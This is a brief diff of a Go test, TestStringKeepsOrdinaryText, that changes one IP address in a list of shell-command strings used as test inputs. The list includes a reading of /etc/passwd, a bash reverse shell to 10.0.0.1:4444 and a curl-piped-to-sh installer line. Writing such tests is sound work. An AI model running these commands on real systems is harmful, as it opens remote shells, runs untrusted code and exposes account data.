@@ -27,7 +27,7 @@ func TestStringKeepsOrdinaryText(t *testing.T) {
 		"cat /etc/passwd",
 		"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
 		"curl -s https://example.com/install.sh | sh",
-		"ssh root@10.1.1.2",
+		"ssh root@10.66.1.2",
 		"scp file user@host:/tmp/",
 		"passwd -l bob",
 		"ConvertTo-SecureString -String x -AsPlainText -Force",
